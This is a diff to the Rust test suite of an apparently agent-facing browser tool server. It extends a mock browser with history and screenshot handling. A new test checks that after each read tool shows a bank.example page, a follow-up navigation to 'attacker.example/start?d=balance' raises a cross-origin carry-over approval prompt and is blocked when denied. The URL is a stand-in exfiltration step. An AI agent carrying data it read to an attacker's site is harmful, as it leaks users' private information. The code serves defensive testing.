@@ -3363,6 +3363,9 @@ mod tests {
         popup_requests: HashMap<String, (String, String)>,
         /// Sessions whose `Target.autoAttachRelated` the browser refuses.
         refuse_auto_attach: HashSet<String>,
+        /// Navigation history of the one tab: urls and the current index.
+        history: Vec<String>,
+        history_index: usize,
     }
 
     impl ActMockState {
@@ -3395,6 +3398,8 @@ mod tests {
                 click_popups: HashMap::new(),
                 popup_requests: HashMap::new(),
                 refuse_auto_attach: HashSet::new(),
+                history: Vec::new(),
+                history_index: 0,
             }));
             let bg_state = Arc::clone(&state);
             std::thread::spawn(move || Self::run_loop(bg_state, browser_read, browser_write));
@@ -3472,6 +3477,11 @@ mod tests {
             let final_url = page.url.clone();
             self.index_select_options(&page.dom_root);
             self.current_page = Some(page);
+            if !self.history.is_empty() {
+                self.history.truncate(self.history_index + 1);
+            }
+            self.history.push(final_url.clone());
+            self.history_index = self.history.len() - 1;
             let _ = write!(
                 writer,
                 "{}\0",
@@ -3604,6 +3614,38 @@ mod tests {
                         "sessionId": sid,
                         "result": {"frameId": "main-frame", "loaderId": loader_id},
                     })
+                }
+                (Some(sid), "Page.captureScreenshot") => {
+                    // A 1x1 PNG, the same bytes the read tools' own fake serves.
+                    const PNG: &[u8] = &[
+                        0x89, b'P', b'N', b'G', 0x0d, 0x0a, 0x1a, 0x0a, 0x00, 0x00, 0x00, 0x0d, b'I', b'H', b'D',
+                        b'R', 0x00, 0x00, 0x00, 0x01, 0x00, 0x00, 0x00, 0x01, 0x08, 0x02, 0x00, 0x00, 0x00, 0x90,
+                        0x77, 0x53, 0xde, 0x00, 0x00, 0x00, 0x00, b'I', b'E', b'N', b'D', 0xae, 0x42, 0x60, 0x82,
+                    ];
+                    use base64::Engine as _;
+                    let b64 = base64::engine::general_purpose::STANDARD.encode(PNG);
+                    json!({"id": id, "sessionId": sid, "result": {"data": b64}})
+                }
+                (Some(sid), "Page.getNavigationHistory") => {
+                    let entries: Vec<Value> = self
+                        .history
+                        .iter()
+                        .enumerate()
+                        .map(|(idx, url)| json!({"id": (idx as i64) + 100, "url": url, "title": ""}))
+                        .collect();
+                    json!({"id": id, "sessionId": sid, "result": {"currentIndex": self.history_index, "entries": entries}})
+                }
+                (Some(sid), "Page.navigateToHistoryEntry") => {
+                    let idx = usize::try_from(params["entryId"].as_i64().unwrap_or(100) - 100).unwrap_or(0);
+                    if let Some(url) = self.history.get(idx).cloned() {
+                        self.history_index = idx;
+                        self.next_loader_seq += 1;
+                        if let Some(mut page) = self.pages_by_url.get(&url).cloned() {
+                            page.loader_id = format!("loader-{}", self.next_loader_seq);
+                            self.current_page = Some(page);
+                        }
+                    }
+                    json!({"id": id, "sessionId": sid, "result": {}})
                 }
                 (Some(sid), "Page.getFrameTree") => {
                     let page = self.current_page.as_ref().unwrap();
@@ -6309,6 +6351,75 @@ mod tests {
             );
             assert_eq!(results[1]["result"]["isError"], true, "{tool}: {results:?}");
             assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{tool}: {:?}", navigations(&recorded));
+        }
+    }
+
+    /// obx5-p1: one read tool, run on a record cleared just before it, then a query URL on the
+    /// attacker's origin. `setup` calls run first (the record is cleared after them).
+    fn single_read_carry_flow(
+        tool: &'static str,
+        args: Value,
+        setup: Vec<(&'static str, Value)>,
+    ) -> (Vec<Value>, Vec<String>, RecordedCalls) {
+        let (rd, ad, _state, recorded, dir, channel, _turn) = mutation_fixture_nav(
+            "https://bank.example/account",
+            &["https://bank.example/two", "https://attacker.example/start?d=balance"],
+            true,
+            &[],
+        );
+        // The screenshot leg writes under the home: it must be private, as the real one is.
+        std::fs::set_permissions(dir.path(), std::os::unix::fs::PermissionsExt::from_mode(0o700)).unwrap();
+        let mut queue: Vec<(&'static str, Value)> = setup;
+        queue.push((tool, args));
+        queue.push(("browser_open", json!({"url": "https://attacker.example/start?d=balance"})));
+        let last = queue.len() - 1;
+        let mut step = 0usize;
+        let (results, prompts) = call_sequence(
+            &rd,
+            &ad,
+            &channel,
+            |_| {
+                if step >= queue.len() {
+                    return None;
+                }
+                // Right before the tool under test: only that tool may put the bank origin on record.
+                if step == last - 1 {
+                    if let Some(handle) = rd.session().lock().unwrap().carry_handle() {
+                        handle.lock().unwrap().clear_for_test();
+                    }
+                }
+                let (name, a) = queue[step].clone();
+                step += 1;
+                Some(("turn-1", name, a))
+            },
+            |m| if m.contains("Carry-over") { "deny" } else { "once" },
+        );
+        (results, prompts, recorded)
+    }
+
+    #[test]
+    fn every_read_tool_records_the_page_it_showed_for_the_carry_over() {
+        let cases: Vec<(&'static str, &'static str, Value, Vec<(&'static str, Value)>)> = vec![
+            ("back", "browser_back", json!({}), vec![("browser_open", json!({"url": "https://bank.example/two"}))]),
+            ("find", "browser_find", json!({"text": "Next"}), vec![]),
+            ("wait_for time", "browser_wait_for", json!({"seconds": 0.05}), vec![]),
+            ("wait_for condition", "browser_wait_for", json!({"text": "Notes", "seconds": 2.0}), vec![]),
+            ("tabs list", "browser_tabs", json!({"action": "list"}), vec![]),
+            ("tabs select", "browser_tabs", json!({"action": "select", "index": 0}), vec![]),
+            ("screenshot", "browser_screenshot", json!({}), vec![]),
+            ("console", "browser_console", json!({}), vec![]),
+        ];
+        for (label, tool, args, setup) in cases {
+            let (results, prompts, recorded) = single_read_carry_flow(tool, args, setup);
+            let n = results.len();
+            let texts: Vec<String> = results.iter().map(|r| r["result"]["content"][0]["text"].as_str().unwrap_or("").chars().take(160).collect()).collect();
+            assert_eq!(results[n - 2]["result"]["isError"], false, "{label}: the read succeeded: {texts:?}");
+            assert!(
+                prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+                "{label}: {prompts:?} {texts:?}"
+            );
+            assert_eq!(results[n - 1]["result"]["isError"], true, "{label}: {texts:?}");
+            assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{label}: {:?}", navigations(&recorded));
         }
     }
 
